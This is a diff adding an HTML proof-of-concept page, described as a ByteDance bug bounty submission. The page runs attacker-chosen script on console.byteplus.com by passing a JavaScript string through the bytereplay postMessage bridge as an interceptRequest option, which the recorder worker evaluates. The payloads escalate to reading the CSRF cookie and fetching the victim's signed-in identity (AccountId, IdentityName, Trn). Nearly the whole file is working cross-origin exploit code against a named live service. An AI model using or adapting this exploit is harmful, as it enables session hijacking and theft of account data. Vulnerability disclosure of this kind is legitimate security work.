@@ -1,0 +1,50 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>PoC: script runs on console.byteplus.com from another site (bytereplay bridge in /datafinder)</title></head>
+<body style="font:14px/1.45 system-ui;margin:16px">
+<p>Security PoC for the ByteDance bug bounty program. Shows that a page on another origin can run script on console.byteplus.com through window.__bytereplay_bridge__. It only shows data to the person who opens it and sends nothing anywhere.</p>
+<button id="go" style="font:16px system-ui;padding:8px 14px">run</button>
+<pre id="log" style="background:#f4f4f4;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+  var Q=new URLSearchParams(location.search), T0=Date.now(), lines=[];
+  var O='https://console.byteplus.com', PAGE=O+'/datafinder/project/2428400/event-analysis';
+  var MODE=['iframe','opener','helper'].indexOf(Q.get('mode'))>=0?Q.get('mode'):'popup', PAY=Q.get('pay')||'ping';
+  function L(s){lines.push(((Date.now()-T0)/1000).toFixed(2)+'s '+s);document.getElementById('log').textContent=lines.join('\n');}
+  // MAIN runs in the page's main thread, in the console.byteplus.com origin
+  var REPORT="try{(window.__zqw||window.opener||window.parent).postMessage({zq:'ran',domain:document.domain,origin:location.origin,href:location.href},'*')}catch(e){};";
+  var MAIN={
+    ping:REPORT,
+    alert:REPORT+"alert(document.domain);",
+    identity:REPORT+"return fetch('/signin/status/identity',{credentials:'include',headers:{'x-csrf-token':(document.cookie.match(/(?:^|; )csrfToken=([^;]+)/)||[])[1]||''}}).then(function(r){return r.json()}).then(function(j){var r=j.Result||{};alert(document.domain+'\\nAccountId: '+r.AccountId+'\\nIdentityName: '+r.IdentityName+'\\nTrn: '+r.Trn)}).catch(function(e){alert(document.domain+' '+e)});"
+  }[PAY]||REPORT;
+  // this string is eval'd by "set requestInterceptor" inside the recorder worker
+  var IR="(function(){var P=RecordingManagerImpl.prototype;if(!P.__zq){P.__zq=1;var orig=P.on;P.on=function(ev,fn){if(typeof fn==='function'&&!P.__zqd){P.__zqd=1;var F=fn.constructor.constructor;new F("+JSON.stringify(MAIN)+").then(function(g){return g()});}return orig.call(this,ev,fn)};}return function(p,h){return {path:p,headers:h}};})()";
+  var w=null, started=false, timer=null;
+  function post(type,payload){w.postMessage({topic:'bytereplay.bridging',message:{type:type,payload:payload||{}}},O);}
+  function start(){
+    if(started) return; started=true; clearInterval(timer);
+    L('send InitRecorder, options.interceptRequest = JS string'); post('InitRecorder',{options:{interceptRequest:IR}});
+    setTimeout(function(){L('send StartRecording'); post('StartRecording',{parent:'zq',refType:'iframe',meta:{}});},300);
+  }
+  addEventListener('message',function(e){
+    if(!w||e.source!==w) return;
+    var d=e.data;
+    if(d&&d.zq){L('SCRIPT RAN: '+JSON.stringify(d)+' event.origin='+e.origin);return;}
+    if(!d||d.topic!=='bytereplay.bridging') return;
+    L('recv '+e.origin+' '+JSON.stringify(d.message).slice(0,300));
+    if(d.message.type==='internal.handshake') post('internal.connected');
+    if(d.message.type==='internal.handshake'||d.message.type==='internal.connected') start();
+  });
+  function run(){
+    if(MODE==='opener'){ open(location.pathname+'?mode=helper&pay='+PAY,'zqh'+Date.now(),'width=700,height=500'); setTimeout(function(){location.href=PAGE;},300); return; }
+    L('attacker origin '+location.origin+' mode='+MODE+' pay='+PAY+' target='+PAGE);
+    if(MODE==='helper'){ w=window.opener; timer=setInterval(function(){try{post('internal.handshake');}catch(e){}},300); return; }
+    if(MODE==='iframe'){var f=document.createElement('iframe');f.style='width:900px;height:420px';document.body.appendChild(f);w=f.contentWindow;f.src=PAGE;return;}
+    w=open(PAGE,'zq'+Date.now()); if(!w){L('popup blocked');return;}
+    timer=setInterval(function(){post('internal.handshake');},300);
+  }
+  document.getElementById('go').onclick=run;
+  L('ready'); if(MODE==='iframe'||MODE==='helper') run();
+})();
+</script></body></html>
